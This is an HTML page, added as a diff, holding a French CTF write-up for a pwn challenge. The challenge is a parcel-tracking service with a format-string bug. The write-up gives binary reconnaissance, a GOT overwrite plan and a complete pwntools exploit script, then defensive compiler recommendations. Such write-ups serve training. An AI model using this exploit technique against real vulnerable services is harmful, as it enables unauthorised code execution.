@@ -1,0 +1,199 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Suivi colis (ColiLomé) — 0dyss3y</title>
+<meta name="description" content="Writeup CTF Pwn : format string non protégé, GOT overwrite sur binaire non-PIE — Ipnet CyberBattle, par 0dyss3y (Shadowalker).">
+<link rel="canonical" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/colilome.html">
+<link rel="alternate" hreflang="fr" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/colilome.html">
+<link rel="alternate" hreflang="en" href="https://einstein306.github.io/0dyss3y-site/en/writeups/ctf/colilome.html">
+<link rel="alternate" hreflang="x-default" href="https://einstein306.github.io/0dyss3y-site/writeups/ctf/colilome.html">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Suivi colis (ColiLomé) — 0dyss3y">
+<meta property="og:description" content="Pwn : format string non protégé, GOT overwrite sur binaire non-PIE.">
+<meta property="og:url" content="https://einstein306.github.io/0dyss3y-site/writeups/ctf/colilome.html">
+<meta property="og:image" content="../../assets/img/og-image.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/svg+xml" href="../../assets/img/favicon.svg">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../../assets/css/tokens.css">
+<link rel="stylesheet" href="../../assets/css/base.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+</head>
+<body>
+<a class="skip-link" href="#contenu">Aller au contenu</a>
+<div class="reading-progress" aria-hidden="true"></div>
+<div class="mobile-header">
+  <a href="../../index.html" class="identity-handle mono">0dyss3y</a>
+  <div style="display:flex; gap:.5rem;">
+    <button class="icon-btn" type="button" data-theme-toggle aria-pressed="false" aria-label="Changer de thème">◐</button>
+    <button class="hamburger" type="button" data-menu-toggle aria-expanded="false" aria-controls="sidebar" aria-label="Ouvrir le menu"><span></span><span></span><span></span></button>
+  </div>
+</div>
+<div class="layout">
+  <aside class="sidebar" id="sidebar">
+    <div class="identity">
+      <div class="identity-initials" aria-hidden="true">JK</div>
+      <div class="identity-handle mono">0dyss3y</div>
+      <div class="identity-name">Joël Ekoué Kouvahe</div>
+      <div class="identity-title">Pentester AD &amp; réseau · Analyste SOC · Formateur en cybersécurité</div>
+    </div>
+    <div class="identity-links">
+      <a href="https://github.com/Einstein306" target="_blank" rel="noopener">↗ GitHub</a>
+      <a href="https://www.linkedin.com/in/joël-ekoue-kouvahe-562a71261" target="_blank" rel="noopener">↗ LinkedIn</a>
+      <a href="mailto:kouvahejoel4@gmail.com">✉ kouvahejoel4@gmail.com</a>
+    </div>
+    <div class="tag-row" aria-label="Domaines couverts">
+      <span class="tag" data-type="infra">AD</span><span class="tag" data-type="offensif">PENTEST</span>
+      <span class="tag" data-type="defensif">SIEM</span><span class="tag" data-type="infra">NETWORK</span>
+      <span class="tag" data-type="offensif">WEB</span><span class="tag" data-type="infra">CTF</span>
+    </div>
+    <nav class="main-nav" aria-label="Navigation principale">
+      <a href="../../index.html">Accueil</a>
+      <a href="../../projets.html">Projets</a>
+      <a href="../../writeups.html" aria-current="page">Writeups</a>
+      <a href="../../parcours.html">Parcours</a>
+      <a href="../../certifications.html">Certifications</a>
+      <a href="../../a-propos.html">À propos</a>
+    </nav>
+    <a class="btn btn-block" href="#" aria-disabled="true" title="CV bientôt disponible">↓ Télécharger mon CV</a>
+    <div class="sidebar-foot">
+      <div class="lang-switch" role="group" aria-label="Langue">
+        <a class="icon-btn is-active" href="colilome.html" data-lang-link="fr" aria-current="true">FR</a>
+        <a class="icon-btn" href="../../en/writeups/ctf/colilome.html" data-lang-link="en">EN</a>
+      </div>
+    </div>
+  </aside>
+
+  <main class="content" id="contenu">
+    <div class="container">
+      <nav class="breadcrumb" aria-label="Fil d'Ariane"><a href="../../writeups.html#ctf">Writeups</a> / CTF / ColiLomé</nav>
+      <header>
+        <div class="card-meta">
+          <span class="tag" data-type="offensif">PWN</span>
+          <span>Ipnet CyberBattle</span><span>·</span><span>Auteur : Shadowalker</span>
+        </div>
+        <h1>Suivi colis (ColiLomé)</h1>
+        <p class="lede">Un terminal de suivi de colis du centre de tri de ColiLomé cache un bug de chaîne de format non protégé — exploité pour détourner l'exécution vers une fonction cachée jamais appelée, sans crasher le service.</p>
+      </header>
+
+      <h2>Contexte &amp; énoncé</h2>
+      <p>L'énoncé décrit un terminal de suivi de colis accessible sur le réseau interne d'exploitation (<code>nc challenge.ipnetcyberbattle.net 4001</code>), avec la consigne de vérifier si le service fuit des données sensibles. Le fichier <code>COLIS.md</code> fourni donne le format des numéros de colis et un exemple connu.</p>
+
+      <h2>Reconnaissance du binaire</h2>
+      <pre><code>$ file suivi
+suivi: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked,
+interpreter /lib64/ld-linux-x86-64.so.2, not stripped</code></pre>
+      <p>Le binaire n'est pas <em>stripped</em> : les noms de fonctions restent visibles, ce qui facilite la rétro-ingénierie. Vérification des protections :</p>
+      <pre><code>$ readelf -h suivi | grep Type
+  Type:  EXEC (Executable file)          # non-PIE -> adresses fixes, pas d'ASLR sur le code
+
+$ readelf -l suivi | grep -A1 GNU_RELRO
+  GNU_RELRO ...                          # présente
+
+$ readelf -d suivi | grep BIND_NOW
+  (rien)                                 # pas de BIND_NOW -> RELRO partielle, GOT réinscriptible</code></pre>
+      <p>Deux points capitaux : le binaire est <strong>non-PIE</strong> (adresses fixes et connues statiquement), et la <strong>RELRO est partielle</strong> (la GOT reste inscriptible pendant toute l'exécution).</p>
+      <p>Un premier passage à <code>strings</code> révèle une chaîne alléchante ressemblant à un flag — mais dans <code>main()</code>, cette chaîne est chargée dans une variable locale jamais réutilisée ni affichée : un leurre pour qui s'arrête à un simple <code>strings</code>.</p>
+
+      <h2>Cartographie des fonctions</h2>
+      <pre><code>$ objdump -d suivi | grep -E "^[0-9a-f]+ <"
+...
+00000000004011f6 &lt;win&gt;:
+00000000004012b8 &lt;luhn_ok&gt;:
+00000000004013ef &lt;track_parcel&gt;:
+00000000004014f2 &lt;add_note&gt;:
+00000000004015b8 &lt;menu&gt;:
+0000000000401645 &lt;main&gt;:</code></pre>
+      <p><code>main()</code> propose une boucle à 3 options : suivre un colis (<code>track_parcel()</code>), ajouter une note de tournée (<code>add_note()</code>), quitter. La fonction <code>win()</code> retient immédiatement l'attention : elle n'est appelée <strong>nulle part</strong> dans le flot normal du programme.</p>
+      <pre><code>void win() {
+    FILE *f = fopen("/flag.txt", "r");
+    if (!f) { puts("flag indisponible"); return; }
+    char buf[128];
+    if (fgets(buf, 0x80, f))
+        fputs(buf, stdout);
+    fclose(f);
+}</code></pre>
+      <p>C'est la fonction cible : il faut rediriger l'exécution vers son adresse.</p>
+
+      <h2>Démarche — analyse des vulnérabilités</h2>
+      <h3>Piste écartée : dépassement de tampon dans track_parcel()</h3>
+      <pre><code>char buf[72];              // rbp-0x50
+memset(buf, 0, 0x40);
+printf("Numero de colis: ");
+fgets(buf, 0x100, stdin);  // 256 octets lus dans un buffer de 72 !</code></pre>
+      <p>Un vrai dépassement de pile existe (256 octets écrits pour 72 alloués), mais la fonction se termine par un <code>__stack_chk_fail</code> : sans fuite préalable du canari, cette voie casse le service au lieu de l'exploiter proprement. Piste laissée de côté.</p>
+
+      <h3>La faille exploitée : format string dans add_note()</h3>
+      <pre><code>char note[272];            // rbp-0x110
+printf("Note de tournee: ");
+fgets(note, 0x100, stdin);
+...
+printf("Enregistre: ");
+printf(note);               // <-- BUG : pas de "%s" !</code></pre>
+      <p><code>note</code> est entièrement contrôlée par l'utilisateur et passée directement comme chaîne de format à <code>printf</code>. Aucun dépassement de buffer, mais un vrai bug de format string exploitable avec <code>%p</code>, <code>%x</code>, <code>%n</code>…</p>
+
+      <h2>Stratégie d'exploitation</h2>
+      <p>Format string non protégé + binaire non-PIE + GOT inscriptible = primitive d'écriture arbitraire classique.</p>
+      <p><strong>1. Trouver l'offset</strong> — motif reconnaissable suivi de plusieurs <code>%N$p</code> pour repérer à quelle position de la pile des arguments variadiques mes propres octets apparaissent :</p>
+      <pre><code>AAAAAAAA-%1$p.%2$p.%3$p.%4$p.%5$p.%6$p...</code></pre>
+      <p>Résultat : le motif apparaît en position <strong>6</strong>.</p>
+      <p><strong>2. Choisir la cible</strong> — l'entrée GOT de <code>puts()</code>, appelée à chaque réaffichage du menu, remplacée par l'adresse de <code>win()</code>. Comme la GOT n'est pas verrouillée et que les adresses sont fixes, aucune fuite préalable n'est nécessaire.</p>
+      <p><strong>3. Construire l'écriture</strong> — <code>pwntools</code> (<code>fmtstr_payload</code>) génère le payload automatiquement :</p>
+      <pre><code>payload = fmtstr_payload(6, {0x404000: 0x4011f6}, write_size='short')</code></pre>
+      <p><strong>4. Déclencher</strong> — le payload est envoyé comme note de tournée. Au tour suivant, <code>menu()</code> appelle <code>puts()</code> pour réafficher les intitulés — sauf que la GOT pointe désormais vers <code>win()</code>. Le programme exécute <code>win()</code>, ouvre <code>/flag.txt</code> et l'imprime, puis reprend son exécution normale (pas de crash, service toujours utilisable).</p>
+
+      <h2>Script final</h2>
+      <pre><code>#!/usr/bin/env python3
+from pwn import *
+
+context.arch = 'amd64'
+elf = ELF('./suivi')
+p = remote('challenge.ipnetcyberbattle.net', 4001)
+
+def add_note(data: bytes):
+    p.recvuntil(b'> ')
+    p.sendline(b'2')
+    p.recvuntil(b'Note de tournee: ')
+    p.sendline(data)
+
+OFFSET   = 6
+got_puts = elf.got['puts']
+win_addr = elf.symbols['win']
+
+payload = fmtstr_payload(OFFSET, {got_puts: win_addr}, write_size='short')
+add_note(payload)
+
+p.sendline(b'3')   # redéclenche menu() -> puts() -> win()
+print(p.recvall(timeout=5).decode(errors='replace'))</code></pre>
+
+      <h2>Solution</h2>
+      <p>L'exécution du script contre le service distant imprime le flag.</p>
+      <p class="flag-masked">Flag : IPNET{••••••••••••••••••••••}</p>
+
+      <h2>Ce que j'en retiens</h2>
+      <p>Un bug de format string anodin en apparence devient une primitive d'exécution de code complète quand il est combiné à un binaire non-PIE et une GOT inscriptible. Le leurre dans les <code>strings</code> m'a aussi rappelé qu'un flag qui apparaît « trop facilement » mérite d'être vérifié dans son contexte d'usage réel avant de le soumettre.</p>
+
+      <h2>Recommandations défensives</h2>
+      <ul>
+        <li>Toujours utiliser <code>printf("%s", note)</code> — ne jamais passer une entrée utilisateur comme chaîne de format.</li>
+        <li>Compiler avec RELRO complète (<code>-Wl,-z,relro,-z,now</code>) pour verrouiller la GOT après le chargement.</li>
+        <li>Compiler en PIE (<code>-fPIE -pie</code>) pour rendre les adresses non prévisibles.</li>
+        <li>Activer <code>-Wformat -Wformat-security</code> à la compilation, qui aurait signalé ce bug immédiatement.</li>
+      </ul>
+
+      <h2>Outils utilisés</h2>
+      <p><code>file</code>, <code>readelf</code>, <code>objdump</code>, <code>strings</code>, Python/<code>pwntools</code> (<code>fmtstr_payload</code>).</p>
+
+      <p class="signoff">C'était Shadowalker…</p>
+    </div>
+    <footer class="site-footer"><div class="container"><nav class="footer-nav" aria-label="Navigation secondaire"><a href="../../articles.html">Articles</a></nav>
+      <p>© 2026 Joël Ekoué Kouvahe (0dyss3y).</p></div></footer>
+  </main>
+</div>
+<script src="../../assets/js/main.js"></script>
+</body>
+</html>
